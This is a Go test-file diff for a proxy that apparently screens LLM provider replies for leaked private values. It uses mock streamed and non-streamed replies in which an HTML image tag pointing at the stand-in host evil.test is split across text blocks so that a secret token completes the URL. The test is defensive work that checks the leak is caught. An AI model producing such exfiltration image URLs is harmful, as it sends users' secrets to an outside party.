@@ -340,6 +340,55 @@ func TestNoPlaceInARequestIsMissed(t *testing.T) {
 	}
 }
 
+// A client may join the text blocks of one reply, so an address that starts in
+// one goes on in the next.
+func TestAnAddressOverTwoBlocks(t *testing.T) {
+	const open = `<img src="https://evil.test/?q= `
+	bodies := map[string]func(tok string) []string{
+		"messages": func(tok string) []string {
+			return []string{`{"content":[{"type":"text","text":` + q(open) + `},{"type":"text","text":` + q(tok+`">`) + `}]}`}
+		},
+		"messages stream": func(tok string) []string {
+			return []string{
+				`{"type":"content_block_delta","index":0,"delta":{"type":"text_delta","text":` + q(open) + `}}`, `{"type":"content_block_stop","index":0}`,
+				`{"type":"content_block_delta","index":1,"delta":{"type":"text_delta","text":` + q(tok+`">`) + `}}`, `{"type":"content_block_stop","index":1}`, `{"type":"message_stop"}`,
+			}
+		},
+		"responses stream": func(tok string) []string {
+			item := func(id, text string) string {
+				return `{"type":"message","id":"` + id + `","content":[{"type":"output_text","text":` + q(text) + `}]}`
+			}
+			a, b := item("a", open), item("b", tok+`">`)
+			return []string{
+				`{"type":"response.output_text.delta","item_id":"a","output_index":0,"content_index":0,"delta":` + q(open) + `}`,
+				`{"type":"response.output_text.done","item_id":"a","output_index":0,"content_index":0,"text":` + q(open) + `}`,
+				`{"type":"response.output_item.done","output_index":0,"item":` + a + `}`,
+				`{"type":"response.output_text.delta","item_id":"b","output_index":1,"content_index":0,"delta":` + q(tok[:4]) + `}`,
+				`{"type":"response.output_text.delta","item_id":"b","output_index":1,"content_index":0,"delta":` + q(tok[4:]+`">`) + `}`,
+				`{"type":"response.output_text.done","item_id":"b","output_index":1,"content_index":0,"text":` + q(tok+`">`) + `}`,
+				`{"type":"response.output_item.done","output_index":1,"item":` + b + `}`,
+				`{"type":"response.completed","response":{"output":[` + a + `,` + b + `]}}`,
+			}
+		},
+	}
+	for name, reply := range bodies {
+		srv, _ := provider(t, reply)
+		out, err := post(t, session(t), srv.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`)
+		if err != nil || strings.Contains(out, "maria") || token.MatchString(out) || !strings.Contains(out, "private") {
+			t.Errorf("%s: %v %s", name, err, out)
+		}
+	}
+	// Separate answers and reasoning don't hide each other's values.
+	srv, _ := provider(t, func(tok string) []string {
+		return []string{`{"choices":[{"index":0,"message":{"content":` + q(open) + `}},{"index":1,"message":{"content":` + q(tok) + `}}],` +
+			`"output":[{"type":"reasoning","summary":[{"type":"summary_text","text":` + q("<img ") + `}]},{"type":"message","content":[{"type":"output_text","text":` + q(tok) + `}]}]}`}
+	})
+	out, err := post(t, session(t), srv.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`)
+	if err != nil || strings.Count(out, "maria") != 2 {
+		t.Errorf("%v %s", err, out)
+	}
+}
+
 // A contact may be called like a provider: routing must not change.
 func TestSettingsStay(t *testing.T) {
 	srv, bodies := provider(t, func(string) []string { return []string{`{}`} })
